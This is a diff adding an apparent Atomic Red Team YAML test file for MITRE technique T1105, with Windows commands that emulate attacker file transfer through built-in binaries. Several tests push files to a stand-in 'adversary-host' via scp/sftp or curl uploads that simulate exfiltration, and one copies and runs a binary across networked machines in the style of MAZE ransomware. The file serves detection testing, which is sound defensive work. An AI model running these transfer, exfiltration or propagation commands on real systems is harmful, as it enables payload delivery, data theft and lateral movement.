@@ -1,0 +1,711 @@
+technique_id: T1105
+name: Ingress Tool Transfer
+platform: windows
+tests:
+- name: certutil download (urlcache)
+  description: Use certutil -urlcache argument to download a file from the web. Note
+    - /urlcache also works!
+  command: 'cmd /c certutil -urlcache -split -f #{remote_file} #{local_path}
+
+    '
+  cleanup: 'del #{local_path} >nul 2>&1
+
+    '
+  input_arguments:
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    local_path:
+      description: Local path to place file
+      type: path
+      default: Atomic-license.txt
+- name: certutil download (verifyctl)
+  description: Use certutil -verifyctl argument to download a file from the web. Note
+    - /verifyctl also works!
+  command: '$datePath = "certutil-$(Get-Date -format yyyy_MM_dd)"
+
+    New-Item -Path $datePath -ItemType Directory
+
+    Set-Location $datePath
+
+    certutil -verifyctl -split -f #{remote_file}
+
+    Get-ChildItem | Where-Object {$_.Name -notlike "*.txt"} | Foreach-Object { Move-Item
+    $_.Name -Destination #{local_path} }
+
+    '
+  cleanup: 'Remove-Item "certutil-$(Get-Date -format yyyy_MM_dd)" -Force -Recurse
+    -ErrorAction Ignore
+
+    '
+  input_arguments:
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    local_path:
+      description: Local path to place file
+      type: path
+      default: Atomic-license.txt
+- name: Windows - BITSAdmin BITS Download
+  description: 'This test uses BITSAdmin.exe to schedule a BITS job for the download
+    of a file.
+
+    This technique is used by Qbot malware to download payloads.'
+  command: 'C:\Windows\System32\bitsadmin.exe /transfer #{bits_job_name} /Priority
+    HIGH #{remote_file} #{local_path}
+
+    '
+  cleanup: 'del #{local_path} >nul 2>&1
+
+    '
+  input_arguments:
+    bits_job_name:
+      description: Name of the created BITS job
+      type: string
+      default: qcxjb7
+    local_path:
+      description: Local path to place file
+      type: path
+      default: '%temp%\Atomic-license.txt'
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+- name: Windows - PowerShell Download
+  description: 'This test uses PowerShell to download a payload.
+
+    This technique is used by multiple adversaries and malware families.'
+  command: '(New-Object System.Net.WebClient).DownloadFile("#{remote_file}", "#{destination_path}")
+
+    '
+  cleanup: 'Remove-Item #{destination_path} -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    destination_path:
+      description: Destination path to file
+      type: path
+      default: $env:TEMP\Atomic-license.txt
+- name: OSTAP Worming Activity
+  description: OSTap copies itself in a specfic way to shares and secondary drives.
+    This emulates the activity.
+  command: 'pushd #{destination_path}
+
+    echo var fileObject = WScript.createobject("Scripting.FileSystemObject");var newfile
+    = fileObject.CreateTextFile("AtomicTestFileT1105.js", true);newfile.WriteLine("This
+    is an atomic red team test file for T1105. It simulates how OSTap worms accross
+    network shares and drives.");newfile.Close(); > AtomicTestT1105.js
+
+    CScript.exe AtomicTestT1105.js //E:JScript
+
+    del AtomicTestT1105.js /Q >nul 2>&1
+
+    del AtomicTestFileT1105.js /Q >nul 2>&1
+
+    popd
+
+    '
+  cleanup: ''
+  input_arguments:
+    destination_path:
+      description: Path to create remote file at. Default is local admin share.
+      type: string
+      default: \\localhost\C$
+- name: svchost writing a file to a UNC path
+  description: 'svchost.exe writing a non-Microsoft Office file to a file with a UNC
+    path.
+
+    Upon successful execution, this will rename cmd.exe as svchost.exe and move it
+    to `c:\`, then execute svchost.exe with output to a txt file.'
+  command: 'copy C:\Windows\System32\cmd.exe C:\svchost.exe
+
+    C:\svchost.exe /c echo T1105 > \\localhost\c$\T1105.txt
+
+    '
+  cleanup: 'del C:\T1105.txt >nul 2>&1
+
+    del C:\\svchost.exe >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Download a File with Windows Defender MpCmdRun.exe
+  description: 'Uses Windows Defender MpCmdRun.exe to download a file from the internet
+    (must have version 4.18 installed).
+
+    The input arguments "remote_file" and "local_path" can be used to specify the
+    download URL and the name of the output file.
+
+    By default, the test downloads the native Red Team license file to the temp directory.
+
+
+    More info and how to find your version can be found here https://lolbas-project.github.io/lolbas/Binaries/MpCmdRun/'
+  command: 'cd "%ProgramData%\Microsoft\Windows Defender\platform\4.18*"
+
+    MpCmdRun.exe -DownloadFile -url #{remote_file} -path #{local_path}
+
+    '
+  cleanup: 'del #{local_path} >nul 2>&1
+
+    del %temp%\MpCmdRun.log >nul 2>&1'
+  input_arguments:
+    remote_file:
+      description: URL of file to download
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    local_path:
+      description: Location to save downloaded file
+      type: path
+      default: '%temp%\Atomic-license.txt'
+- name: File Download via PowerShell
+  description: Use PowerShell to download and write an arbitrary file from the internet.
+    Example is from the 2021 Threat Detection Report by Red Canary.
+  command: '(New-Object Net.WebClient).DownloadString(''#{target_remote_file}'') |
+    Out-File #{output_file}; Invoke-Item #{output_file}
+
+    '
+  cleanup: ''
+  input_arguments:
+    target_remote_file:
+      description: File to download
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/4042cb3433bce024e304500dcfe3c5590571573a/LICENSE.txt
+    output_file:
+      description: File to write to
+      type: string
+      default: LICENSE.txt
+- name: File download with finger.exe on Windows
+  description: 'Simulate a file download using finger.exe. Connect to localhost by
+    default, use custom input argument to test finger connecting to an external server.
+
+    Because this is being tested on the localhost, you should not be expecting a successful
+    connection
+
+    https://www.exploit-db.com/exploits/48815
+
+    https://www.bleepingcomputer.com/news/security/windows-10-finger-command-can-be-abused-to-download-or-steal-files/'
+  command: 'finger base64_filedata@#{remote_host}
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_host:
+      description: Remote hostname or IP address
+      type: string
+      default: localhost
+- name: Download a file with IMEWDBLD.exe
+  description: 'Use IMEWDBLD.exe (built-in to windows) to download a file. This will
+    throw an error for an invalid dictionary file.
+
+    Downloaded files can be found in "%LocalAppData%\Microsoft\Windows\INetCache\<8_RANDOM_ALNUM_CHARS>/<FILENAME>[1].<EXTENSION>"
+    or `%LocalAppData%\Microsoft\Windows\INetCache\IE\<8_RANDOM_ALNUM_CHARS>/<FILENAME>[1].<EXTENSION>.
+
+    Run "Get-ChildItem -Path C:\Users\<USERNAME>\AppData\Local\Microsoft\Windows\INetCache\
+    -Include <FILENAME>* -Recurse -Force -File -ErrorAction SilentlyContinue" without
+    quotes and adding the correct username and file name to locate the file.'
+  command: '$imewdbled = $env:SystemRoot + "\System32\IME\SHARED\IMEWDBLD.exe"
+
+    & $imewdbled #{remote_url}
+
+    '
+  cleanup: "$inetcache = $env:LOCALAPPDATA + \"\\Microsoft\\Windows\\INetCache\\\"\
+    \ \n$file_to_be_removed = [string[]] (Get-ChildItem -Path $inetcache -Include\
+    \ #{file_name}* -Recurse -Force -File -ErrorAction SilentlyContinue)\nif(\"\"\
+    \ -ne \"$file_to_be_removed\") { Remove-Item \"$file_to_be_removed\" -ErrorAction\
+    \ Ignore }\n"
+  input_arguments:
+    remote_url:
+      description: Location of file to be downloaded.
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1105/T1105.yaml
+    file_name:
+      description: Name of the file to be downloaded without extension.
+      type: string
+      default: T1105
+- name: Curl Download File
+  description: 'The following native utilizes native curl.exe, or downloads it if
+    not installed, to download a remote DLL and output to a number of directories
+    to simulate malicious behavior.
+
+    Expected output will include whether the file downloaded successfully or not.'
+  command: '#{curl_path} -k #{file_download} -o c:\users\public\music\allthethingsx64.dll
+
+    #{curl_path} -k #{file_download} --output c:\users\public\music\allthethingsx64.dll
+
+    #{curl_path} -k #{file_download} -o c:\programdata\allthethingsx64.dll
+
+    #{curl_path} -k #{file_download} -o %Temp%\allthethingsx64.dll
+
+    '
+  cleanup: 'del c:\users\public\music\allthethingsx64.dll >nul 2>&1
+
+    del c:\users\public\music\allthethingsx64.dll >nul 2>&1
+
+    del c:\programdata\allthethingsx64.dll >nul 2>&1
+
+    del %Temp%\allthethingsx64.dll >nul 2>&1
+
+    '
+  input_arguments:
+    file_download:
+      description: File to download
+      type: string
+      default: https://github.com/redcanaryco/atomic-red-team/raw/058b5c2423c4a6e9e226f4e5ffa1a6fd9bb1a90e/atomics/T1218.010/bin/AllTheThingsx64.dll
+    curl_path:
+      description: path to curl.exe
+      type: path
+      default: C:\Windows\System32\Curl.exe
+- name: Curl Upload File
+  description: 'The following native utilizes native curl.exe, or downloads it if
+    not installed, to upload a txt file to simulate data exfiltration
+
+    Expected output will include whether the file uploaded successfully or not.'
+  command: '#{curl_path} -T #{file_path} #{remote_destination}
+
+    #{curl_path} --upload-file #{file_path} #{remote_destination}
+
+    #{curl_path} -d #{file_path} #{remote_destination}
+
+    #{curl_path} --data #{file_path} #{remote_destination}
+
+    '
+  cleanup: ''
+  input_arguments:
+    curl_path:
+      description: path to curl.exe
+      type: path
+      default: C:\Windows\System32\Curl.exe
+    remote_destination:
+      description: Remote destination
+      type: string
+      default: www.example.com
+    file_path:
+      description: File to upload
+      type: string
+      default: c:\temp\atomictestfile.txt
+- name: Download a file with Microsoft Connection Manager Auto-Download
+  description: "Uses the cmdl32 to download arbitrary file from the internet. The\
+    \ cmdl32 package is allowed to install the profile used to launch the VPN connection.\
+    \ However, the config is modified to download the arbitary file. \nThe issue of\
+    \ cmdl32.exe detecting and deleting the payload by identifying it as not a VPN\
+    \ Servers profile is avoided by setting a temporary TMP folder and denying the\
+    \ delete permission to all files for the user.\nUpon successful execution the\
+    \ test will open calculator and Notepad executable for 10 seconds.\nreference:\n\
+    https://twitter.com/ElliotKillick/status/1455897435063074824\nhttps://github.com/LOLBAS-Project/LOLBAS/pull/151\n\
+    https://lolbas-project.github.io/lolbas/Binaries/Cmdl32/\nhttps://strontic.github.io/xcyclopedia/library/cmdl32.exe-FA1D5B8802FFF4A85B6F52A52C871BBB.html"
+  command: "\"#{Path_to_file}\" 1>NUL \n"
+  cleanup: 'del /f/s/q %temp%\T1105 >nul 2>&1
+
+    rmdir /s/q %temp%\T1105 >nul 2>&1
+
+    '
+  input_arguments:
+    Path_to_file:
+      description: Path to the Batch script
+      type: path
+      default: PathToAtomicsFolder\T1105\src\T1105.bat
+- name: MAZE Propagation Script
+  description: "This test simulates MAZE ransomware's propogation script that searches\
+    \ through a list of computers, tests connectivity to them, and copies a binary\
+    \ file to the Windows\\Temp directory of each one. \nUpon successful execution,\
+    \ a specified binary file will attempt to be copied to each online machine, a\
+    \ list of the online machines, as well as a list of offline machines will be output\
+    \ to a specified location.\nReference: https://www.fireeye.com/blog/threat-research/2020/05/tactics-techniques-procedures-associated-with-maze-ransomware-incidents.html"
+  command: "$machine_list = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105MachineList.txt\"\
+    \n$offline_list = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105OfflineHosts.txt\"\
+    \n$completed_list = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105CompletedHosts.txt\"\
+    \nforeach ($machine in get-content -path \"$machine_list\")\n{if (test-connection\
+    \ -Count 1 -computername $machine -quiet) \n{cmd /c copy \"#{binary_file}\" \"\
+    \\\\$machine\\#{remote_drive_letter}$#{exe_remote_folder}\"\necho $machine >>\
+    \ \"$completed_list\"\nwmic /node: \"$machine\" process call create \"regsvr32.exe\
+    \ /i #{remote_drive_letter}:#{exe_remote_folder}\"}\nelse\n{echo $machine >> \"\
+    $offline_list\"}}\n"
+  cleanup: "if (test-path \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105CompletedHosts.txt\"\
+    ) \n{foreach ($machine in get-content -path \"PathToAtomicsFolder\\..\\ExternalPayloads\\\
+    T1105CompletedHosts.txt\")\n{wmic /node: \"$machine\" process where name='\"regsvr32.exe\"\
+    ' call terminate | out-null\nRemove-Item -path \"\\\\$machine\\#{remote_drive_letter}$#{exe_remote_folder}\"\
+    \ -force -erroraction silentlycontinue}}\nRemove-Item -path \"PathToAtomicsFolder\\\
+    ..\\ExternalPayloads\\T1105OfflineHosts.txt\" -erroraction silentlycontinue\n\
+    Remove-item -path \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105CompletedHosts.txt\"\
+    \ -erroraction silentlycontinue\n"
+  input_arguments:
+    binary_file:
+      description: Binary file to copy to remote machines
+      type: string
+      default: $env:comspec
+    exe_remote_folder:
+      description: Path to store executable on remote machine (no drive letter)
+      type: string
+      default: \Windows\Temp\T1105.exe
+    remote_drive_letter:
+      description: Remote drive letter
+      type: string
+      default: C
+- name: Printer Migration Command-Line Tool UNC share folder into a zip file
+  description: Create a ZIP file from a folder in a remote drive
+  command: "del %TEMP%\\PrintBrm.zip >nul 2>&1 \n#{Path_PrintBrm} -b -d #{Path_unc}\
+    \  -f %TEMP%\\PrintBrm.zip -O FORCE\n"
+  cleanup: 'del %TEMP%\PrintBrm.zip >nul 2>&1
+
+    '
+  input_arguments:
+    Path_unc:
+      description: Path to the UNC folder
+      type: path
+      default: \\127.0.0.1\c$\AtomicRedTeam\atomics\T1105\src\
+    Path_PrintBrm:
+      description: Path to PrintBrm.exe
+      type: path
+      default: C:\Windows\System32\spool\tools\PrintBrm.exe
+- name: Lolbas replace.exe use to copy file
+  description: 'Copy file.cab to destination
+
+    Reference: https://lolbas-project.github.io/lolbas/Binaries/Replace/'
+  command: 'del %TEMP%\redcanary.cab >nul 2>&1
+
+    #{Path_replace} "#{replace_cab}" %TEMP% /A
+
+    '
+  cleanup: 'del %TEMP%\redcanary.cab >nul 2>&1
+
+    '
+  input_arguments:
+    replace_cab:
+      description: Path to the cab file
+      type: path
+      default: PathToAtomicsFolder\T1105\src\redcanary.cab
+    Path_replace:
+      description: Path to replace.exe
+      type: path
+      default: C:\Windows\System32\replace.exe
+- name: Lolbas replace.exe use to copy UNC file
+  description: 'Copy UNC file to destination
+
+    Reference: https://lolbas-project.github.io/lolbas/Binaries/Replace/'
+  command: 'del %TEMP%\redcanary.cab >nul 2>&1
+
+    #{Path_replace} #{replace_cab} %TEMP% /A
+
+    '
+  cleanup: 'del %TEMP%\redcanary.cab >nul 2>&1
+
+    '
+  input_arguments:
+    replace_cab:
+      description: UNC Path to the cab file
+      type: path
+      default: \\127.0.0.1\c$\AtomicRedTeam\atomics\T1105\src\redcanary.cab
+    Path_replace:
+      description: Path to replace.exe
+      type: path
+      default: C:\Windows\System32\replace.exe
+- name: certreq download
+  description: Use certreq to download a file from the web
+  command: 'certreq.exe -Post -config #{remote_file} c:\windows\win.ini #{local_path}'
+  cleanup: 'del #{local_path} >nul 2>&1'
+  input_arguments:
+    local_path:
+      description: Local path to place file
+      type: string
+      default: '%temp%\Atomic-license.txt'
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://example.com
+- name: Download a file using wscript
+  description: Use wscript to run a local VisualBasic file to download a remote file
+  command: 'wscript.exe "#{vbscript_file}"
+
+    '
+  cleanup: del Atomic-License.txt >nul 2>&1
+  input_arguments:
+    vbscript_file:
+      description: Full path to the VisualBasic downloading the file
+      type: string
+      default: PathToAtomicsFolder\T1105\src\T1105-download-file.vbs
+- name: Nimgrab - Transfer Files
+  description: Use nimgrab.exe to download a file from the web.
+  command: 'cmd /c "PathToAtomicsFolder\..\ExternalPayloads\nimgrab.exe" #{remote_file}
+    #{destination_path}
+
+    '
+  cleanup: 'del #{destination_path} >nul 2>&1
+
+    '
+  input_arguments:
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    destination_path:
+      description: Destination path to file
+      type: path
+      default: $env:TEMP\Atomic-license.txt
+- name: iwr or Invoke Web-Request download
+  description: 'Use ''iwr'' or "Invoke-WebRequest" -URI argument to download a file
+    from the web. Note: without -URI also works in some versions.'
+  command: 'powershell.exe iwr -URI #{remote_file} -Outfile #{local_path}
+
+    '
+  cleanup: 'del %temp%\Atomic-license.txt >nul 2>&1
+
+    '
+  input_arguments:
+    remote_file:
+      description: URL of file to copy
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    local_path:
+      description: Local path to place file
+      type: path
+      default: '%temp%\Atomic-license.txt'
+- name: Arbitrary file download using the Notepad++ GUP.exe binary
+  description: 'GUP is an open source signed binary used by Notepad++ for software
+    updates, and can be used to download arbitrary files(.zip) from internet/github.
+
+    [Reference](https://x.com/nas_bench/status/1535322182863179776?s=20)
+
+    Upon execution, a sample zip file will be downloaded to C:\Temp\Sample folder'
+  command: 'mkdir "c:\Temp"
+
+    cd #{working_dir}
+
+    GUP.exe -unzipTo "" "C:\Temp" "Sample #{target_file_url} #{target_file_sha256}"'
+  cleanup: rmdir /s /q "C:\Temp\Sample" >nul 2>nul
+  input_arguments:
+    target_file_url:
+      description: 'URL of the target ZIP file (Eg: https://example.com/test.zip)'
+      type: url
+      default: https://getsamplefiles.com/download/zip/sample-2.zip
+    working_dir:
+      description: The directory where GUP.exe & it's dependecies exists
+      type: path
+      default: PathToAtomicsFolder\T1105\bin\
+    gup_executable:
+      description: GUP is an open source signed binary used by Notepad++ for software
+        updates
+      type: String
+      default: PathToAtomicsFolder\T1105\bin\GUP.exe
+    target_file_sha256:
+      description: SHA256 value of target ZIP file
+      type: string
+      default: CAC4D26F32CA629DFB10FE614ED00EB1066A0C0011386290D3426C3DE2E53AC6
+- name: File Download with Sqlcmd.exe
+  description: 'One of the windows packages ''Sqlcmd.exe'' can be abused to download
+    malicious files from C2 servers
+
+    This native will exhibit the similar behavior by downloading a sample zip file
+    from src directory of this Technique folder via GitHub URL'
+  command: 'sqlcmd -i #{remote_url} -o #{local_file_path}'
+  cleanup: rm "#{local_file_path}" 2>$null | Out-Null
+  input_arguments:
+    remote_url:
+      description: URL of the C2 Server from where file/s need to be downloaded
+      type: url
+      default: https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1105/src/T1105.zip
+    local_file_path:
+      description: The local file path along with filename to where the file needs
+        to be downloaded and placed.
+      type: path
+      default: C:\T1105.zip
+- name: Remote File Copy using PSCP
+  description: Copy a staged file using PSCP.exe to a public target location.
+  command: 'fsutil file createnew C:\Temp\T1105_scp.zip 1048576
+
+    echo y | #{pscp_binary} -P #{scp_port} -pw #{scp_password} #{exfil_package} #{scp_user}@#{target_location}:#{target_filename}
+
+    '
+  cleanup: 'del /f /q #{exfil_package}
+
+    '
+  input_arguments:
+    pscp_url:
+      description: pscp.exe download path
+      type: string
+      default: https://the.earth.li/~sgtatham/putty/latest/w64/pscp.exe
+    pscp_binary:
+      description: PSCP binary location
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\pscp.exe
+    scp_user:
+      description: Username of the SCP user
+      type: string
+      default: atomic
+    scp_password:
+      description: Password for the SCP User
+      type: string
+      default: atomic
+    scp_port:
+      description: port for the remote server
+      type: string
+      default: '22'
+    exfil_package:
+      description: path to exfil package
+      type: path
+      default: C:\Temp\T1105_scp.zip
+    target_location:
+      description: Remote location where the data will be copied to.
+      type: string
+      default: 127.0.0.1
+    target_filename:
+      description: Filename on the destination.
+      type: string
+      default: T1105_scp.zip
+- name: Windows push file using scp.exe
+  description: This test simulates pushing files using SCP on a Windows environment.
+  command: "# Check if the folder exists, create it if it doesn't\n$folderPath = \"\
+    #{local_path}\"\nif (-Not (Test-Path -Path $folderPath)) {\n    New-Item -Path\
+    \ $folderPath -ItemType Directory\n}\n\n# Create the file\n$filePath = Join-Path\
+    \ -Path $folderPath -ChildPath \"#{file_name}\"\nNew-Item -Path $filePath -ItemType\
+    \ File -Force\nWrite-Output \"File created: $filePath\"\n\n# Attack command\n\
+    scp.exe #{local_path}\\#{file_name} #{username}@#{remote_host}:#{remote_path}\n"
+  cleanup: '$filePath = Join-Path -Path "#{local_path}" -ChildPath "#{file_name}"
+
+    Remove-Item -Path $filePath -Force -erroraction silentlycontinue
+
+    Write-Output "File deleted: $filePath"
+
+    '
+  input_arguments:
+    remote_path:
+      description: Path of folder to copy
+      type: path
+      default: /tmp/
+    remote_host:
+      description: Remote host to send
+      type: string
+      default: adversary-host
+    local_path:
+      description: Local path to copy from
+      type: path
+      default: C:\temp
+    file_name:
+      description: Name of the file to transfer
+      type: string
+      default: T1105.txt
+    username:
+      description: User account to authenticate on remote host
+      type: string
+      default: adversary
+- name: Windows pull file using scp.exe
+  description: This test simulates pulling files using SCP on a Windows environment.
+  command: 'scp.exe #{username}@#{remote_host}:#{remote_path} #{local_path}
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_path:
+      description: Path of folder to pull
+      type: path
+      default: /tmp/T1105.txt
+    remote_host:
+      description: Remote host to pull from
+      type: string
+      default: adversary-host
+    local_path:
+      description: Local path to receive files
+      type: path
+      default: C:\temp
+    username:
+      description: User account to authenticate on remote host
+      type: string
+      default: adversary
+- name: Windows push file using sftp.exe
+  description: This test simulates pushing files using SFTP on a Windows environment.
+  command: "# Check if the folder exists, create it if it doesn't\n$folderPath = \"\
+    #{local_path}\"\nif (-Not (Test-Path -Path $folderPath)) {\n    New-Item -Path\
+    \ $folderPath -ItemType Directory\n}\n# Create the file\n$filePath = Join-Path\
+    \ -Path $folderPath -ChildPath \"#{file_name}\"\nNew-Item -Path $filePath -ItemType\
+    \ File -Force\nWrite-Output \"File created: $filePath\"\n# Attack command\necho\
+    \ \"put #{local_path}\\#{file_name}\" | sftp #{username}@#{remote_host}:#{remote_path}\n"
+  cleanup: '$filePath = Join-Path -Path "#{local_path}" -ChildPath "#{file_name}"
+
+    Remove-Item -Path $filePath -Force
+
+    Write-Output "File deleted: $filePath"
+
+    '
+  input_arguments:
+    remote_path:
+      description: Path of folder to copy
+      type: path
+      default: /tmp
+    remote_host:
+      description: Remote host to send
+      type: string
+      default: adversary-host
+    local_path:
+      description: Local path to receive sftp
+      type: path
+      default: C:\temp
+    file_name:
+      description: Name of the file to transfer
+      type: string
+      default: T1105.txt
+    username:
+      description: User account to authenticate on remote host
+      type: string
+      default: adversary
+- name: Windows pull file using sftp.exe
+  description: This test simulates pulling files using SFTP on a Windows environment.
+  command: 'sftp.exe #{username}@#{remote_host}:#{remote_path} #{local_path}
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_path:
+      description: Path of file to pull
+      type: path
+      default: /tmp/T1105.txt
+    remote_host:
+      description: Remote host to pull from
+      type: string
+      default: adversary-host
+    local_path:
+      description: Local path to receive files
+      type: path
+      default: C:\temp
+    username:
+      description: User account to authenticate on remote host
+      type: string
+      default: adversary
+- name: Download a file with OneDrive Standalone Updater
+  description: 'Uses OneDrive Standalone Updater to download a file from a specified
+    URL by setting up the required registry keys.
+
+    This technique can be used to download files without executing anomalous executables.
+
+    Reference: https://lolbas-project.github.io/lolbas/Binaries/OneDriveStandaloneUpdater/'
+  command: "if (-not (Test-Path \"#{onedrive_path}\")) {\n    Write-Host \"OneDriveStandaloneUpdater.exe\
+    \ not found at #{onedrive_path}. Test cannot continue.\"\n    exit 1\n}\n\nNew-Item\
+    \ -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\" -Force |\
+    \ Out-Null\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\"\
+    \ -Name \"UpdateRingSettingURLFromOC\" -Value \"#{remote_url}\" -Type String -Force\n\
+    Set-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\"\
+    \ -Name \"ODSUUpdateXMLUrlFromOC\" -Value \"#{remote_url}\" -Type String -Force\n\
+    Set-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\"\
+    \ -Name \"UpdateXMLUrlFromOC\" -Value \"#{remote_url}\" -Type String -Force\n\
+    Set-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\"\
+    \ -Name \"UpdateOfficeConfigTimestamp\" -Value 99999999999 -Type QWord -Force\n\
+    \n# Run OneDrive Standalone Updater\n& \"#{onedrive_path}\"\n"
+  cleanup: 'Remove-Item -Path "HKCU:\Software\Microsoft\OneDrive\UpdateOfficeConfig"
+    -Force -ErrorAction Ignore
+
+    Remove-Item -Path "$env:LOCALAPPDATA\Microsoft\OneDrive\StandaloneUpdater\PreSignInSettingsConfig.json"
+    -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    remote_url:
+      description: URL to download file from
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt
+    onedrive_path:
+      description: Path to OneDrive Standalone Updater executable
+      type: path
+      default: C:\Users\$env:USERNAME\AppData\Local\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe
